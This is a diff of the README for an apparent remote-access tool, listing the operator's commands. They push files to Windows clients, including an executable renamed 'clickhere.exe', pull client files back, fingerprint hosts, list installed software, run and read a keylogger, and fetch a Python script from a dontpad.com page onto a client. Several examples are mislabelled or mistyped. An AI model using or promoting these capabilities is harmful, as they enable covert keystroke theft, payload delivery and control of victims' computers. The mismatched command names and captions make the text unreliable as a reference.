@@ -34,25 +34,29 @@ If you click in any client name you'll came across with the control panel, that 
 
 **-clear** ⇨ Clear all content in the Client Terminal window
 
-**-fontsize <int>** ⇨ Change the fontsize of Client Terminal
+**-fontsize** ⇨ Change the fontsize of Client Terminal
      
     -fontsize 13
 
 **-restart** ⇨ Sends a signal to client restart the script
 
-**-print** ⇨ Saves the terminal output to a text file.
+**-print** ⇨ Saves all the Client Terminal content to a text file.
 
-**-history** ⇨ Shows the history of commands.
+**-history** ⇨ Shows the history of commands typed in the client Terminal.
 
-**-restore** ⇨ Restores the last STDOUT.
+**-restore** ⇨ Restores the TDOUT of last command typed.
 
 **-fput** ⇨ Fput will create a crypt version of file of server path and will send the bytes to the client. For usage you'll need to set the path of file that you want to send <server_path> and set the path where the file will be saved <client_path>.
      
+    Kali Linux: server - Windows: client
+
     -fput /home/kali/desktop/script.ps1 /: C:\Users\Lsy\Desktop\script.ps1
 
     -fput /home/kali/desktop/sample.exe /: C:/Users/Lsy/Desktop/clickhere.exe
 
 **-fget** ⇨ Similar of the Fput, the client will create an encrypted version of the file and send bytes to the server. For usage you'll need to set the path of file that you want to donwload <client_path> and set the path where the file will be saved <server_path>.
+
+    Kali Linux: server - Windows: client
      
     -fput C:\Users\Lsy\Desktop\image.png /: /home/kali/image.png
 
@@ -60,22 +64,38 @@ If you click in any client name you'll came across with the control panel, that 
 
 # Lite Terminal
 
--help 
-                               
-     Shows all reserved commands of Lite Terminal
--clear    
-                           
-     Clears all content in the Lite Terminal window
+**-help** ⇨ Shows all reserved commands of Lite Terminal.
 
--info                                Shows informations about host.
--fontsize <int>                      Sets the font size.
--history                             Shows the history of commands.
--softwares                           Lists the softwares installed on host.
--keylogger start                     Start the keylogger function.
--keylogger stop                      Stop the keylogger function.
--keylogger print                     Shows the keylogger log.
--webget <URL> -f <file_path>         Download a file from URL.
--webraw <URL> -f <file_path>         Download content from raw page.
--svideosize <width>:<height>         Sets the size of stream window.
+**-clear** ⇨ Clears all content in the Lite Terminal window.
+
+**-info** ⇨ Shows all information about host contained in the host fingerprint.
+
+**-fontsize** ⇨ Change the fontsize of client Terminal.
+     
+    -fontsize 13
+
+**-history** ⇨ Shows the history of commands typed in the client Terminal.
+
+**-softwares** ⇨ Sends a signal to client to list all installed softwares and returns to server the list of softwares.
+
+**-keylogger start** ⇨ Starts the keyboard capture on the client side.
+
+**-keylogger stop** ⇨ Stops the keyboard capture on the client side.
+
+**-keylogger print** ⇨ Gets the typed keys log.
+
+**-webget** ⇨ Download a file from URL.
+
+    Downloading the steam installer - Client: Kali Linux
+
+    -wget https://cdn.akamai.steamstatic.com/client/installer/SteamSetup.exe -f /home/kali/desktop/steam.exe 
+
+**-webraw** ⇨ Download the text of a RAW HTTP page.
+
+     Downloading the steam installer - Client: Windows
+
+    -webraw http://dontpad.com/blackmambaframework.txt -f C:\Users\Lsy\Desktop\python_script.py
+
+**-svideosizeSets** ⇨ Sets the size of video stream window.
 
 
